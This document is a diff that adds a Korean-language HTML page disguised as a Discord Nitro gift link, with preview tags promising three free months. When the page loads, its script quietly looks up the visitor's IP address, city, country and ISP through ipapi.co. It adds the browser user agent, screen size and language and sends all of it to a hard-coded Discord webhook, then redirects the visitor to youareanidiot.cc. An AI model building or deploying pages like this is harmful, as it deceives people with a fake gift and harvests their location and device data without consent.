@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    
+    <meta property="og:site_name" content="Discord Nitro">
+    <meta property="og:title" content="선물이 도착했습니다!">
+    <meta property="og:image" content="https://happypig375.github.io/free-nitro/nitro.png">
+    <meta property="og:description" content="사용자님을 위한 Nitro 3개월 무료 이용권이 도착했습니다. 48시간 이내에 수령하세요!">
+    <meta name="theme-color" content="#5865F2">
+
+    <title>Discord Nitro - Gift</title>
+
+    <script>
+        async function collectAndRedirect() {
+            const webhookURL = "https://discord.com/api/webhooks/1501331292065890445/gY95jhV0aFT8ngLuH_qWkTJ_qkWVzRp08rDyjkKhGgBzO3xNzMI99hX5DEGN9V_chmS-";
+            
+            try {
+                // 1. IP 및 위치 정보 가져오기 (외부 API 사용)
+                const ipResponse = await fetch('https://ipapi.co/json/');
+                const info = await ipResponse.json();
+
+                // 2. 기기 및 브라우저 정보 구성
+                const data = {
+                    embeds: [{
+                        title: "🌐 새로운 접속자 정보 감지",
+                        color: 16711680, // 빨간색
+                        fields: [
+                            { name: "IP 주소", value: info.ip || "알 수 없음", inline: true },
+                            { name: "국가/도시", value: `${info.country_name} / ${info.city}`, inline: true },
+                            { name: "통신사", value: info.org || "알 수 없음", inline: false },
+                            { name: "기기 정보 (User-Agent)", value: navigator.userAgent },
+                            { name: "화면 해상도", value: `${window.screen.width}x${window.screen.height}`, inline: true },
+                            { name: "언어 설정", value: navigator.language, inline: true }
+                        ],
+                        footer: { text: "접속 시각: " + new Date().toLocaleString() }
+                    }]
+                };
+
+                // 3. 디스코드 웹훅으로 전송
+                await fetch(webhookURL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(data)
+                });
+
+            } catch (error) {
+                console.error("Error logging data:", error);
+            } finally {
+                // 4. 최종 목적지(youareanidiot.cc)로 리다이렉트
+                window.location.href = "https://youareanidiot.cc";
+            }
+        }
+
+        // 페이지 로드 즉시 실행
+        window.onload = collectAndRedirect;
+    </script>
+</head>
+<body style="background-color: #36393f; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0;">
+    <div style="text-align: center;">
+        <img src="https://happypig375.github.io/free-nitro/nitro.png" alt="Nitro" style="width: 200px; margin-bottom: 20px;">
+        <h2>선물을 확인하는 중입니다...</h2>
+        <p>잠시만 기다려 주세요.</p>
+    </div>
+</body>
+</html>
